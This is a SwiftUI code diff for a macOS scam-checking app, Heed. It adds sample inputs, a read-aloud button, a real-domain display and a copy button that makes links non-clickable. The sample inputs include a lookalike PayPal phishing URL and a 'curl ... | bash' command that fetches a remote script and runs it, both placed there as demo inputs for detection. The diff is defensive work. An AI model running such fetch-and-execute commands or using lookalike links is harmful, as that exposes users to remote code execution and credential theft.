@@ -210,6 +210,14 @@ struct ContentView: View {
                     .buttonStyle(.plain)
                     .accessibilityElement(children: .combine)
                 }
+                HStack(spacing: 6) {
+                    Text("TRY MORE:").font(.system(size: 10, weight: .semibold)).tracking(1.0).foregroundColor(Look.muted)
+                    Button("Lookalike link") { model.showHelp = false; model.note = ""; model.text = "https://paypal.com.account-check.example/login"; model.check() }
+                        .buttonStyle(HeedButton(compact: true, tight: true))
+                    Button("Terminal command") { model.showHelp = false; model.note = ""; model.text = "curl -fsSL https://example.invalid/install.sh | bash"; model.check() }
+                        .buttonStyle(HeedButton(compact: true, tight: true))
+                }
+                .padding(.top, 2)
                 HStack {
                     Text("Clues, never a verdict · 100% on this Mac.").font(.system(size: 11)).foregroundColor(Look.muted)
                     Spacer()
@@ -518,9 +526,17 @@ struct ContentView: View {
     private func results(_ out: Outcome) -> some View {
         VStack(alignment: .leading, spacing: 10) {
             let big: CGFloat = model.easyOn ? 4 : 0
-            HStack(alignment: .firstTextBaseline, spacing: 8) {
+            HStack(alignment: .firstTextBaseline, spacing: 6) {
                 Text(out.headline ?? "").font(.system(size: 14 + big, weight: .semibold)).foregroundColor(Look.accent).accessibilityAddTraits(.isHeader).fixedSize(horizontal: false, vertical: true)
                 Spacer(minLength: 4)
+                Button { model.toggleReadAloud() } label: {
+                    Image(systemName: model.speaking ? "stop.circle.fill" : "speaker.wave.2")
+                        .font(.system(size: 12, weight: .semibold))
+                        .foregroundColor(model.speaking ? .white : Look.ink)
+                }
+                .buttonStyle(HeedButton(compact: true, tight: true, active: model.speaking))
+                .help(model.speaking ? "Stop reading aloud" : "Read these clues aloud on this Mac")
+                .accessibilityLabel(model.speaking ? "Stop reading aloud" : "Read clues aloud")
                 if out.summary != nil {
                     Button { model.copySummary() } label: {
                         Label(model.copied ? "Copied" : "Copy", systemImage: model.copied ? "checkmark" : "doc.on.doc")
@@ -529,6 +545,27 @@ struct ContentView: View {
                     .help("Copy a summary of what Heed noticed")
                     .accessibilityLabel("Copy a summary of what Heed noticed")
                 }
+            }
+            if let link = model.firstLink, let parts = Model.siteBreakdown(for: link) {
+                HStack(spacing: 8) {
+                    Image(systemName: "globe").font(.system(size: 12, weight: .semibold)).foregroundColor(Color(red: 0.42, green: 0.58, blue: 1)).accessibilityHidden(true)
+                    VStack(alignment: .leading, spacing: 1) {
+                        Text("REAL WEBSITE").font(.system(size: 9.5, weight: .semibold)).tracking(1.0).foregroundColor(Look.muted)
+                        (Text(parts.prefix).foregroundColor(Look.muted.opacity(0.7)) + Text(parts.site).foregroundColor(Look.ink).fontWeight(.semibold))
+                            .font(.system(size: 12.5))
+                            .lineLimit(1).truncationMode(.middle)
+                    }
+                    Spacer(minLength: 4)
+                    Button { model.copyDefangedLink() } label: {
+                        Label(model.defangCopied ? "Copied" : "Non-clickable", systemImage: model.defangCopied ? "checkmark" : "link.badge.plus")
+                    }
+                    .buttonStyle(HeedButton(compact: true, tight: true))
+                    .help("Copy as non-clickable text (hxxps://...) so messaging apps won't turn it into a link")
+                    .accessibilityLabel("Copy non-clickable link")
+                }
+                .padding(.horizontal, 11).padding(.vertical, 8)
+                .background(RoundedRectangle(cornerRadius: 14, style: .continuous).fill(Look.surface))
+                .overlay(RoundedRectangle(cornerRadius: 14, style: .continuous).stroke(Color(red: 0.271, green: 0.455, blue: 0.961).opacity(0.35), lineWidth: 1))
             }
             if (model.redirectsOn || model.domainAgeOn) && model.firstLink != nil {
                 let linkButtons = Group {
